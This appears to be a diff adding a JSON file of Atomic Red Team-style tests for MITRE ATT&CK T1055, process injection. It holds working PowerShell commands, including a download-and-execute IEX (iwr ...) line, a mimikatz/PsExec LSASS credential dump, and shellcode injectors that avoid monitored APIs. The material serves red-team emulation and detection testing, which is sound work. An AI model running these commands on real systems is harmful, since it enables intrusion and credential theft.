@@ -1,0 +1,85 @@
+{
+  "ID": "T1055",
+  "Title": "Process Injection",
+  "Description": "Adversaries inject code into the address space of separate live processes in order to evade process-based defenses and elevate privileges, executing malicious payloads under the guise of legitimate process activity.",
+  "atomic_tests": [
+    {
+      "title": "Shellcode execution via VBA",
+      "auto_generated_guid": "1c91e740-1729-4329-b779-feba6e71d048",
+      "description": "Injects shellcode into a newly created process via a VBA macro executed in 64-bit Microsoft Word.",
+      "command": "[Net.ServicePointManager]::SecurityProtocol = [Net.SecurityProtocolType]::Tls12\nIEX (iwr \"https://raw.githubusercontent.com/redcanaryco/atomic-red-team/master/atomics/T1204.002/src/Invoke-MalDoc.ps1\" -UseBasicParsing)\nInvoke-Maldoc -macroFile \"#{txt_path}\" -officeProduct \"Word\" -sub \"Execute\"\n"
+    },
+    {
+      "title": "Remote Process Injection in LSASS via mimikatz",
+      "auto_generated_guid": "3203ad24-168e-4bec-be36-f79b13ef8a83",
+      "description": "Uses mimikatz via PsExec to remotely dump LSASS process content for RID 500 by injecting a new thread into the process.",
+      "command": "\"#{psexec_path}\" /accepteula \\\\#{machine} -c #{mimikatz_path} \"lsadump::lsa /inject /id:500\" \"exit\"\n"
+    },
+    {
+      "title": "Section View Injection",
+      "auto_generated_guid": "c6952f41-6cf0-450a-b352-2ca8dae7c178",
+      "description": "Creates a local section view containing shellcode, maps a corresponding remote section view into a target process, and starts a thread in the target process using the remote view as the start address.",
+      "command": "$notepad = Start-Process notepad -passthru\nStart-Process \"$PathToAtomicsFolder\\T1055\\bin\\x64\\InjectView.exe\"\n"
+    },
+    {
+      "title": "Dirty Vanity process Injection",
+      "auto_generated_guid": "49543237-25db-497b-90df-d0a0a6e8fe2c",
+      "description": "Clones a parent process using the undocumented RtlCreateProcessReflection API and writes shellcode into the forked child process for execution.",
+      "command": "Start-Process \"$PathToAtomicsFolder\\T1055\\bin\\x64\\redVanity.exe\" #{pid}\n"
+    },
+    {
+      "title": "Read-Write-Execute process Injection",
+      "auto_generated_guid": "0128e48e-8c1a-433a-a11a-a5387384f1e1",
+      "description": "Injects shellcode into an existing RWX section of a legitimate PE's memory using LoadLibrary, GetModuleInformation, GetModuleHandleA, RtlCopyMemory, and CreateThread, avoiding VirtualAlloc/WriteProcessMemory/ProtectVirtualMemory.",
+      "command": "$address = (& \"$PathToAtomicsFolder\\T1055\\bin\\x64\\searchVuln.exe\" \"$PathToAtomicsFolder\\T1055\\bin\\x64\\vuln_dll\\\" | Out-String | Select-String -Pattern \"VirtualAddress: (\\w+)\").Matches.Groups[1].Value\n& \"PathToAtomicsFolder\\T1055\\bin\\x64\\RWXinjectionLocal.exe\" \"#{vuln_dll}\" $address\n"
+    },
+    {
+      "title": "Process Injection with Go using UuidFromStringA WinAPI",
+      "auto_generated_guid": "2315ce15-38b6-46ac-a3eb-5e21abef2545",
+      "description": "Loads shellcode into memory via UuidFromStringA and executes it through EnumSystemLocalesA, avoiding VirtualAlloc, WriteProcessMemory, and CreateThread.",
+      "command": "$PathToAtomicsFolder\\T1055\\bin\\x64\\UuidFromStringA.exe -debug\n"
+    },
+    {
+      "title": "Process Injection with Go using EtwpCreateEtwThread WinAPI",
+      "auto_generated_guid": "7362ecef-6461-402e-8716-7410e1566400",
+      "description": "Allocates and copies shellcode into the current process's memory, then executes it by calling EtwpCreateEtwThread from ntdll.dll.",
+      "command": "$PathToAtomicsFolder\\T1055\\bin\\x64\\EtwpCreateEtwThread.exe -debug\n"
+    },
+    {
+      "title": "Remote Process Injection with Go using RtlCreateUserThread WinAPI",
+      "auto_generated_guid": "a0c1725f-abcd-40d6-baac-020f3cf94ecd",
+      "description": "Writes shellcode into a remote process's memory and executes it by creating a thread via RtlCreateUserThread.",
+      "command": "$process = Start-Process #{spawn_process_path} -passthru\n$PathToAtomicsFolder\\T1055\\bin\\x64\\RtlCreateUserThread.exe -pid $process.Id -debug\n"
+    },
+    {
+      "title": "Remote Process Injection with Go using CreateRemoteThread WinAPI",
+      "auto_generated_guid": "69534efc-d5f5-4550-89e6-12c6457b9edd",
+      "description": "Writes shellcode into a remote process's memory and executes it by creating a remote thread via CreateRemoteThread from Kernel32.dll.",
+      "command": "$process = Start-Process #{spawn_process_path} -passthru\n$PathToAtomicsFolder\\T1055\\bin\\x64\\CreateRemoteThread.exe -pid $process.Id -debug\n"
+    },
+    {
+      "title": "Remote Process Injection with Go using CreateRemoteThread WinAPI (Natively)",
+      "auto_generated_guid": "2a4ab5c1-97ad-4d6d-b5d3-13f3a6c94e39",
+      "description": "Writes shellcode into a remote process's memory and executes it via CreateRemoteThread, manually loading the required DLLs and procedures instead of using the windows package.",
+      "command": "$process = Start-Process #{spawn_process_path} -passthru\n$PathToAtomicsFolder\\T1055\\bin\\x64\\CreateRemoteThreadNative.exe -pid $process.Id -debug\n"
+    },
+    {
+      "title": "Process Injection with Go using CreateThread WinAPI",
+      "auto_generated_guid": "2871ed59-3837-4a52-9107-99500ebc87cb",
+      "description": "Allocates memory in the current process, copies in shellcode, and executes it via CreateThread using the golang.org/x/sys/windows package.",
+      "command": "$PathToAtomicsFolder\\T1055\\bin\\x64\\CreateThread.exe -debug\n"
+    },
+    {
+      "title": "Process Injection with Go using CreateThread WinAPI (Natively)",
+      "auto_generated_guid": "2a3c7035-d14f-467a-af94-933e49fe6786",
+      "description": "Allocates memory in the current process, copies in shellcode, and executes it via CreateThread, manually loading the required DLLs and procedures instead of using the windows package.",
+      "command": "$PathToAtomicsFolder\\T1055\\bin\\x64\\CreateThreadNative.exe -debug\n"
+    },
+    {
+      "title": "UUID custom process Injection",
+      "auto_generated_guid": "0128e48e-8c1a-433a-a11a-a5304734f1e1",
+      "description": "Stores shellcode on the heap as UUID strings, converts it back to binary at runtime using custom UuidToString/UuidFromString implementations, and executes it via EnumSystemLocalesA without using VirtualAlloc, WriteProcessMemory, or CreateThread.",
+      "command": "Start-Process \"#{exe_binary}\"\nStart-Sleep -Seconds 7\nGet-Process -Name Notepad -ErrorAction SilentlyContinue | Stop-Process -Force"
+    }
+  ]
+}
